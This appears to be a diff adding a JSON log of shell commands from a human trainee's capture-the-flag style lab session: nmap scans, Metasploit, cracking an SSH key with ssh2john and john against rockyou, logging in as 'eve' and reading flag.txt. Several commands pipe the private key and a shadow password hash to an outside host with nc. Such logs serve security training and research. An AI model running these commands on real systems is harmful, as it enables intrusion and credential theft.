@@ -1,0 +1,299 @@
+{
+ "session_id": "svabensky-Locust_3302_2020-07-15_sandbox-80-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1594797822.816085,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap -A 172.18.1.5",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap -A -p 1-65536",
+   "t_start": 289.33951783180237,
+   "t_enter": 289.33951783180237,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nmap -A -p 1-65536 172.18.1.5",
+   "t_start": 306.5909550189972,
+   "t_enter": 306.5909550189972,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap -A -p 1-65535 172.18.1.5",
+   "t_start": 313.40476393699646,
+   "t_enter": 313.40476393699646,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "msfconsole",
+   "t_start": 750.0821290016174,
+   "t_enter": 750.0821290016174,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ip a",
+   "t_start": 908.5408308506012,
+   "t_enter": 908.5408308506012,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap -A 10.1.17.4",
+   "t_start": 1528.4630777835846,
+   "t_enter": 1528.4630777835846,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "vim key",
+   "t_start": 1678.211609840393,
+   "t_enter": 1678.211609840393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "ssh2john",
+   "t_start": 1753.2104849815369,
+   "t_enter": 1753.2104849815369,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "john key",
+   "t_start": 1795.160166978836,
+   "t_enter": 1795.160166978836,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "cat key | nc hxx.cz 8080",
+   "t_start": 1915.0646369457245,
+   "t_enter": 1915.0646369457245,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "locate *2john",
+   "t_start": 2007.8925139904022,
+   "t_enter": 2007.8925139904022,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "/usr/share/john/ssh2john.py key > key.hash",
+   "t_start": 2190.942834854126,
+   "t_enter": 2190.942834854126,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "john key.hash",
+   "t_start": 2198.99849486351,
+   "t_enter": 2198.99849486351,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "cat key.hash",
+   "t_start": 2237.02684879303,
+   "t_enter": 2237.02684879303,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "echo 'eve:$6$eDIUpTqNub/vHNdW$1OxDFqCfsUBdhYWqY6f2P37WcGUznmP7BCEmEADlIkvxkpjzOy3zv3MJTxAC53a1oPtoBpvzRksNCzO4pppiy.:18451:0:99999:7:::' |nc hxx.cz 8080",
+   "t_start": 3137.7973668575287,
+   "t_enter": 3137.7973668575287,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "echo 'eve:$6$eDIUpTqNub/vHNdW$1OxDFqCfsUBdhYWqY6f2P37WcGUznmP7BCEmEADlIkvxkpjzOy3zv3MJTxAC53a1oPtoBpvzRksNCzO4pppiy.:18451:0:99999:7:::' | nc hxx.cz 8080",
+   "t_start": 3164.4989788532257,
+   "t_enter": 3164.4989788532257,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ls",
+   "t_start": 3892.9729437828064,
+   "t_enter": 3892.9729437828064,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "./ssh2john.py key > key2.hash",
+   "t_start": 3934.633420944214,
+   "t_enter": 3934.633420944214,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "john key2.hash",
+   "t_start": 3943.803263902664,
+   "t_enter": 3943.803263902664,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "locate *ockyou*",
+   "t_start": 3972.81671500206,
+   "t_enter": 3972.81671500206,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "john --wordlist=/usr/share/wordlists/rockyou.txt key2.hash",
+   "t_start": 3991.883605003357,
+   "t_enter": 3991.883605003357,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "ssh -h",
+   "t_start": 4094.5623319149017,
+   "t_enter": 4094.5623319149017,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "ssh -i key eve@10.1.17.4",
+   "t_start": 4142.5993309021,
+   "t_enter": 4142.5993309021,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "chmod 600 key",
+   "t_start": 4159.818568944931,
+   "t_enter": 4159.818568944931,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "ssh -i key eve@10.1.17.4",
+   "t_start": 4161.917348861694,
+   "t_enter": 4161.917348861694,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "ssh -i key eve@10.1.17.4",
+   "t_start": 4189.121100902557,
+   "t_enter": 4189.121100902557,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "ls",
+   "t_start": 4254.206957817078,
+   "t_enter": 4254.206957817078,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "cd top-secret/",
+   "t_start": 4257.330041885376,
+   "t_enter": 4257.330041885376,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "ls",
+   "t_start": 4258.289942979813,
+   "t_enter": 4258.289942979813,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "cat flag.txt",
+   "t_start": 4261.1631779670715,
+   "t_enter": 4261.1631779670715,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "cat /usr/share/wordlists/rockyou.txt |wc",
+   "t_start": 4445.657439947128,
+   "t_enter": 4445.657439947128,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
